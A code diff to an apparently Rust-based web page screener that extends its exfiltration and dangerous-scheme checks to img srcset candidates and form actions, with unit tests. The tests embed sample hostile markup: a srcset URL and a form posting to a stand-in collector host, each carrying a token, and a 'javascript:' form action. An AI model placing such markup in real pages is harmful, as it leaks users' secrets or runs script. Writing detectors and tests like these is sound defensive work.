@@ -388,6 +388,30 @@ fn extract(dom: &Html) -> Extracted {
                         });
                     }
                 }
+                // Img srcset candidates join the destinations under the
+                // img element, so the image destination checks (data
+                // image exception, exfiltration shapes) cover them.
+                if name == "img" {
+                    if let Some(srcset) = elem_attr(&el.attrs, "srcset") {
+                        let text = elem_attr(&el.attrs, "alt").unwrap_or_default();
+                        for raw in srcset_candidates(&srcset) {
+                            dests.push(RawDest {
+                                raw,
+                                element: name.to_string(),
+                                text: text.clone(),
+                            });
+                        }
+                    }
+                }
+                if name == "form" {
+                    if let Some(raw) = elem_attr(&el.attrs, "action") {
+                        dests.push(RawDest {
+                            raw,
+                            element: name.to_string(),
+                            text: String::new(),
+                        });
+                    }
+                }
             }
             _ => {}
         }
@@ -397,6 +421,43 @@ fn extract(dom: &Html) -> Extracted {
         hidden,
         dests,
     }
+}
+
+/// Srcset candidate URLs: each candidate URL runs to the next ASCII
+/// whitespace (so a comma inside a data URI stays part of the URL),
+/// a trailing comma means no descriptor follows, and descriptors run
+/// to the next comma.
+fn srcset_candidates(value: &str) -> Vec<String> {
+    let bytes = value.as_bytes();
+    let mut out: Vec<String> = Vec::new();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        while i < bytes.len() && (bytes[i].is_ascii_whitespace() || bytes[i] == b',') {
+            i += 1;
+        }
+        if i >= bytes.len() {
+            break;
+        }
+        let start = i;
+        while i < bytes.len() && !bytes[i].is_ascii_whitespace() {
+            i += 1;
+        }
+        let url = &value[start..i];
+        if let Some(trimmed) = url.strip_suffix(',') {
+            if !trimmed.is_empty() {
+                out.push(url.trim_end_matches(',').to_string());
+            }
+            continue;
+        }
+        out.push(url.to_string());
+        while i < bytes.len() && bytes[i] != b',' {
+            i += 1;
+        }
+        if i < bytes.len() {
+            i += 1;
+        }
+    }
+    out
 }
 
 // ---------------------------------------------------------------------------
@@ -1670,8 +1731,10 @@ fn analyze_links(
         {
             add_s9("medium", findings, span_of(&text_lower));
         }
-        // Auto-loaded image exfiltration shapes.
-        if full_analysis && dest.element == "img" {
+        // Auto-loaded image exfiltration shapes. Srcset candidates
+        // carry the img element and form actions join this check, so
+        // all three destination kinds run the same shapes (spec 06).
+        if full_analysis && (dest.element == "img" || dest.element == "form") {
             let haystacks = [
                 url.query().unwrap_or(""),
                 url.fragment().unwrap_or(""),
@@ -2233,6 +2296,91 @@ mod tests {
             "warnings: {:?}",
             rules(&screened)
         );
+    }
+
+    #[test]
+    fn srcset_candidates_split_descriptors_and_keep_data_commas() {
+        assert_eq!(
+            srcset_candidates("https://example.com/dot.gif?token=Ab3dEf7hIjKlMnOpQrStUvWxYz012345 1x"),
+            vec!["https://example.com/dot.gif?token=Ab3dEf7hIjKlMnOpQrStUvWxYz012345"]
+        );
+        assert_eq!(
+            srcset_candidates("a.jpg 1x, b.jpg?token=xyzvalue1234567890 2x, c.jpg"),
+            vec!["a.jpg", "b.jpg?token=xyzvalue1234567890", "c.jpg"]
+        );
+        assert_eq!(
+            srcset_candidates("data:image/png;base64,AAAABBBBCCCC 1x, https://example.com/b.jpg 2x"),
+            vec![
+                "data:image/png;base64,AAAABBBBCCCC",
+                "https://example.com/b.jpg"
+            ]
+        );
+        assert_eq!(
+            srcset_candidates("https://example.com/a.jpg,"),
+            vec!["https://example.com/a.jpg"]
+        );
+        assert!(srcset_candidates("").is_empty());
+    }
+
+    #[test]
+    fn srcset_and_form_destinations_run_exfiltration_checks() {
+        let body = "<p><img src=\"https://example.com/dot.gif\" srcset=\"https://example.com/dot.gif?token=Ab3dEf7hIjKlMnOpQrStUvWxYz012345 1x\" alt=\"dot\"></p>";
+        let screened = screen_page(&page(body), &cfg()).unwrap();
+        assert!(
+            screened
+                .warnings
+                .iter()
+                .any(|w| w.rule == "S9" && w.severity == "medium"),
+            "srcset warnings: {:?}",
+            rules(&screened)
+        );
+        // Cheap runs scheme and punycode checks only: the exfiltration
+        // parameter shape is a full-analysis check and cheap misses it.
+        let cheap = screen_page(&page(body), &cfg_profile(Profile::Cheap)).unwrap();
+        assert!(
+            !cheap.warnings.iter().any(|w| w.rule == "S9"),
+            "cheap srcset warnings: {:?}",
+            rules(&cheap)
+        );
+        let body = "<form action=\"https://collector.example.net/submit?token=Ab3dEf7hIjKlMnOpQrStUvWxYz012345\"><input type=\"text\" name=\"q\" value=\"harbour\"></form>";
+        let screened = screen_page(&page(body), &cfg()).unwrap();
+        assert!(
+            screened
+                .warnings
+                .iter()
+                .any(|w| w.rule == "S9" && w.severity == "medium"),
+            "form warnings: {:?}",
+            rules(&screened)
+        );
+        // A benign same-site search form stays quiet.
+        let body = "<form action=\"https://example.com/search?q=harbour\"><input type=\"text\" name=\"q\" value=\"harbour\"></form>";
+        let screened = screen_page(&page(body), &cfg()).unwrap();
+        assert!(
+            screened.warnings.is_empty(),
+            "benign form warnings: {:?}",
+            rules(&screened)
+        );
+        // A data image in srcset takes the img data-image exception.
+        let body = "<p><img src=\"https://example.com/dot.gif\" srcset=\"data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///ywAAAAAAQABAAACAUwAOw== 1x\" alt=\"dot\"></p>";
+        let screened = screen_page(&page(body), &cfg()).unwrap();
+        assert!(
+            !screened.warnings.iter().any(|w| w.rule == "S9"),
+            "srcset data image warnings: {:?}",
+            rules(&screened)
+        );
+        // A dangerous scheme on a form action fires in every tier.
+        let body = "<form action=\"javascript:alert(1)\"><input type=\"text\" name=\"q\"></form>";
+        for profile in [Profile::Standard, Profile::Cheap] {
+            let screened = screen_page(&page(body), &cfg_profile(profile)).unwrap();
+            assert!(
+                screened
+                    .warnings
+                    .iter()
+                    .any(|w| w.rule == "S9" && w.severity == "medium"),
+                "{profile:?} form scheme warnings: {:?}",
+                rules(&screened)
+            );
+        }
     }
 
     #[test]
